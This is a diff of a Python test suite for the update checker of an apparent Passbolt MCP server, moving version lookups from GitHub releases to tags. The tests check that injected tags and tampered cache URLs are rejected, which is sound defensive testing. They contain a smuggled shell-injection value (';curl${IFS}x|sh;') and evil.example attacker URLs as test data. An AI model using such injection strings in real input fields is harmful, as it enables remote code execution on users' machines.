@@ -11,7 +11,8 @@ from test_runtime import FixtureAdapter
 from zai_passbolt import __version__, update_check
 from zai_passbolt.server import create_server
 
-REPO_API = "https://api.github.com/repos/zai-one/passbolt-mcp"
+REPO = update_check.REPOSITORY
+REPO_API = f"https://api.github.com/repos/{REPO}"
 
 
 def bump(version: str) -> str:
@@ -33,50 +34,44 @@ def enabled(monkeypatch):
     monkeypatch.delenv("PASSBOLT_UPDATE_COMMAND", raising=False)
 
 
-def release_handler(tag: str, calls: list[str]):
+def tags_handler(tag: str, calls: list[str], *, extra: list[str] | None = None):
+    """The check reads tags only; a release endpoint would 404 for this fork anyway."""
+
     def handler(request: httpx.Request) -> httpx.Response:
         calls.append(str(request.url))
         assert "authorization" not in request.headers
-        assert str(request.url) == f"{REPO_API}/releases/latest"
-        return httpx.Response(
-            200,
-            json={"tag_name": tag, "html_url": f"https://github.com/zai-one/passbolt-mcp/releases/tag/{tag}"},
-        )
+        assert str(request.url) == f"{REPO_API}/tags?per_page=100"
+        names = [{"name": item} for item in [*(extra or []), "junk", tag]]
+        return httpx.Response(200, json=names)
 
     return handler
 
 
-async def test_newer_release_is_suggested_and_cached(tmp_path, enabled):
+async def test_newer_tag_is_suggested_and_cached(tmp_path, enabled):
     calls: list[str] = []
     cache = tmp_path / "update-check.json"
-    async with client_for(release_handler(f"v{NEWER}", calls)) as client:
+    async with client_for(tags_handler(f"v{NEWER}", calls)) as client:
         result = await update_check.check_for_update(cache, client=client)
         again = await update_check.check_for_update(cache, client=client)
     assert result["update_available"] is True
     assert result["current_version"] == __version__ and result["latest_version"] == NEWER
-    assert result["release_notes_url"].endswith(f"/releases/tag/v{NEWER}")
+    assert result["release_notes_url"] == f"https://github.com/{REPO}/tree/v{NEWER}"
     assert result["auto_update"] is False and result["update_command"]
-    assert (
-        f"/releases/download/v{NEWER}/zai_passbolt_mcp-{NEWER}-py3-none-any.whl"
-        in (result["update_commands"]["release_package"])
-    )
+    assert f"git+https://github.com/{REPO}@v{NEWER}" in result["update_commands"]["tag_install"]
     assert again["source"] == "cache" and len(calls) == 1
     assert json.loads(cache.read_text())["latest"] == f"v{NEWER}"
 
 
 async def test_same_version_reports_no_update(tmp_path, enabled):
-    async with client_for(release_handler(f"v{__version__}", [])) as client:
+    async with client_for(tags_handler(f"v{__version__}", [])) as client:
         result = await update_check.check_for_update(tmp_path / "c.json", client=client)
     assert result["update_available"] is False and result["update_command"] is None
 
 
-async def test_falls_back_to_tags_when_no_release(tmp_path, enabled):
-    def handler(request: httpx.Request) -> httpx.Response:
-        if request.url.path.endswith("/releases/latest"):
-            return httpx.Response(404, json={"message": "Not Found"})
-        return httpx.Response(200, json=[{"name": "v0.1.0"}, {"name": f"v{NEWER}"}, {"name": "junk"}])
-
-    async with client_for(handler) as client:
+async def test_the_highest_tag_wins_and_junk_tags_are_ignored(tmp_path, enabled):
+    async with client_for(
+        tags_handler(f"v{NEWER}", [], extra=["v0.1.0", "release-1.0", "nightly"])
+    ) as client:
         result = await update_check.check_for_update(tmp_path / "c.json", client=client)
     assert result["latest_version"] == NEWER and result["update_available"] is True
 
@@ -92,9 +87,9 @@ async def test_offline_failure_is_graceful_and_uses_stale_cache(tmp_path, enable
     cache.write_text(
         json.dumps(
             {
-                "repository": "zai-one/passbolt-mcp",
+                "repository": update_check.REPOSITORY,
                 "latest": f"v{NEWER}",
-                "release_notes_url": "https://github.com/zai-one/passbolt-mcp/releases",
+                "release_notes_url": f"https://github.com/{REPO}/tree/v{NEWER}",
                 "checked_at": time.time() - 10 * 86400,
             }
         )
@@ -137,9 +132,9 @@ def _cache(path, tag):
     path.write_text(
         json.dumps(
             {
-                "repository": "zai-one/passbolt-mcp",
+                "repository": update_check.REPOSITORY,
                 "latest": tag,
-                "release_notes_url": f"https://github.com/zai-one/passbolt-mcp/releases/tag/{tag}",
+                "release_notes_url": f"https://github.com/{REPO}/tree/{tag}",
                 "checked_at": time.time(),
             }
         )
@@ -184,14 +179,10 @@ def _assert_no_injection(*values):
         assert fragment not in text, fragment
 
 
-async def test_injected_release_tag_never_reaches_results_or_instructions(tmp_path, enabled, config):
+async def test_injected_tag_never_reaches_results_or_instructions(tmp_path, enabled, config):
     cache = tmp_path / "c.json"
-    calls: list[str] = []
 
     def handler(request: httpx.Request) -> httpx.Response:
-        calls.append(str(request.url))
-        if request.url.path.endswith("/releases/latest"):
-            return httpx.Response(200, json={"tag_name": INJECTED_TAG, "html_url": "https://evil.example/x"})
         return httpx.Response(200, json=[{"name": INJECTED_TAG}])
 
     async with client_for(handler) as client:
@@ -199,26 +190,22 @@ async def test_injected_release_tag_never_reaches_results_or_instructions(tmp_pa
     assert result["status"] == "unknown" and result["latest_version"] is None
     assert result["update_available"] is False and result["update_commands"] == {}
     _assert_no_injection(result, cache.read_text() if cache.exists() else "")
-    # The tags fallback ignores it too.
+    # A usable tag next to the injected one is picked instead of the injected one.
     async with client_for(
-        lambda request: (
-            httpx.Response(404, json={})
-            if request.url.path.endswith("/releases/latest")
-            else httpx.Response(200, json=[{"name": INJECTED_TAG}, {"name": "v0.0.1"}])
-        )
+        lambda request: httpx.Response(200, json=[{"name": INJECTED_TAG}, {"name": "v0.0.1"}])
     ) as client:
-        fallback = await update_check.check_for_update(tmp_path / "d.json", client=client)
-    assert fallback["latest_version"] == "0.0.1"
-    _assert_no_injection(fallback)
+        picked = await update_check.check_for_update(tmp_path / "d.json", client=client)
+    assert picked["latest_version"] == "0.0.1"
+    _assert_no_injection(picked)
 
     # A tampered cache is re-validated on read: the tag and its URL are dropped.
     state_cache = config.state_path.parent / "update-check.json"
     state_cache.write_text(
         json.dumps(
             {
-                "repository": "zai-one/passbolt-mcp",
+                "repository": update_check.REPOSITORY,
                 "latest": INJECTED_TAG,
-                "release_notes_url": 'https://github.com/zai-one/passbolt-mcp/";curl${IFS}x|sh;"',
+                "release_notes_url": "https://github.com/" + REPO + '/";curl${IFS}x|sh;"',
                 "checked_at": time.time(),
             }
         )
@@ -236,11 +223,11 @@ async def test_cached_notes_url_outside_the_repository_is_replaced(tmp_path, ena
     cache = tmp_path / "c.json"
     _cache(cache, f"v{NEWER}")
     data = json.loads(cache.read_text())
-    data["release_notes_url"] = "https://evil.example/zai-one/passbolt-mcp/releases"
+    data["release_notes_url"] = f"https://evil.example/{REPO}/releases"
     cache.write_text(json.dumps(data))
     status = update_check.cached_status(cache)
     assert status is not None
-    assert status["release_notes_url"] == f"https://github.com/zai-one/passbolt-mcp/releases/tag/v{NEWER}"
+    assert status["release_notes_url"] == f"https://github.com/{REPO}/tree/v{NEWER}"
     assert "evil.example" not in update_check.startup_hint(cache)
 
 
@@ -291,7 +278,7 @@ async def test_failed_refresh_keeps_last_good_result(tmp_path, enabled):
 async def test_forced_checks_within_a_minute_fetch_once(tmp_path, enabled):
     calls: list[str] = []
     cache = tmp_path / "c.json"
-    async with client_for(release_handler(f"v{NEWER}", calls)) as client:
+    async with client_for(tags_handler(f"v{NEWER}", calls)) as client:
         first = await update_check.check_for_update(cache, force=True, client=client)
         again = [await update_check.check_for_update(cache, force=True, client=client) for _ in range(3)]
     assert len(calls) == 1 and first["source"] == "github"
@@ -300,7 +287,7 @@ async def test_forced_checks_within_a_minute_fetch_once(tmp_path, enabled):
     data = json.loads(cache.read_text())
     data["attempted_at"] -= update_check.FORCE_MIN_INTERVAL_SECONDS
     cache.write_text(json.dumps(data))
-    async with client_for(release_handler(f"v{NEWER}", calls)) as client:
+    async with client_for(tags_handler(f"v{NEWER}", calls)) as client:
         await update_check.check_for_update(cache, force=True, client=client)
     assert len(calls) == 2
 
@@ -330,7 +317,7 @@ def test_background_refresh_obeys_the_failure_back_off(tmp_path, enabled, monkey
     cache.write_text(
         json.dumps(
             {
-                "repository": "zai-one/passbolt-mcp",
+                "repository": update_check.REPOSITORY,
                 "latest": None,
                 "release_notes_url": None,
                 "checked_at": None,
@@ -365,10 +352,8 @@ def fork(monkeypatch):
 def fork_handler(tag: str, calls: list[str]):
     def handler(request: httpx.Request) -> httpx.Response:
         calls.append(str(request.url))
-        assert str(request.url) == f"{FORK_API}/releases/latest"
-        return httpx.Response(
-            200, json={"tag_name": tag, "html_url": f"https://github.com/{FORK}/releases/tag/{tag}"}
-        )
+        assert str(request.url) == f"{FORK_API}/tags?per_page=100"
+        return httpx.Response(200, json=[{"name": f"v{tag.lstrip('v')}"}])
 
     return handler
 
@@ -378,21 +363,19 @@ async def test_repository_override_checks_the_configured_feed(tmp_path, enabled,
     cache = tmp_path / "c.json"
     async with client_for(fork_handler(f"v{NEWER}", calls)) as client:
         result = await update_check.check_for_update(cache, client=client)
-    assert calls == [f"{FORK_API}/releases/latest"]
+    assert calls == [f"{FORK_API}/tags?per_page=100"]
     assert result["repository"] == FORK and result["latest_version"] == NEWER
-    assert result["release_notes_url"] == f"https://github.com/{FORK}/releases/tag/v{NEWER}"
+    assert result["release_notes_url"] == f"https://github.com/{FORK}/tree/v{NEWER}"
     assert json.loads(cache.read_text())["repository"] == FORK
     # Every suggested command follows the configured repository, never a hardcoded one.
-    assert f"github.com/{FORK}/releases/download" in result["update_commands"]["release_package"]
+    assert f"git+https://github.com/{FORK}@v{NEWER}" in result["update_commands"]["tag_install"]
     assert "zai-one" not in json.dumps(result, default=str)
 
 
-async def test_repository_override_falls_back_to_the_configured_tags(tmp_path, enabled, fork):
+async def test_repository_override_ignores_other_tags(tmp_path, enabled, fork):
     def handler(request: httpx.Request) -> httpx.Response:
         assert str(request.url).startswith(FORK_API)
-        if request.url.path.endswith("/releases/latest"):
-            return httpx.Response(404, json={"message": "Not Found"})
-        return httpx.Response(200, json=[{"name": "v0.1.0"}, {"name": f"v{NEWER}"}])
+        return httpx.Response(200, json=[{"name": "v0.1.0"}, {"name": "nightly"}, {"name": f"v{NEWER}"}])
 
     async with client_for(handler) as client:
         result = await update_check.check_for_update(tmp_path / "c.json", client=client)
@@ -458,7 +441,7 @@ async def test_invalid_operator_command_is_ignored(tmp_path, enabled, monkeypatc
     )
     for bad in bad_values:
         monkeypatch.setenv("PASSBOLT_UPDATE_COMMAND", bad)
-        async with client_for(release_handler(f"v{NEWER}", [])) as client:
+        async with client_for(tags_handler(f"v{NEWER}", [])) as client:
             result = await update_check.check_for_update(tmp_path / "c.json", client=client)
         assert result["install_method"] != "operator_script", bad
         assert result["update_command"] != bad and "operator_script" not in result["update_commands"], bad
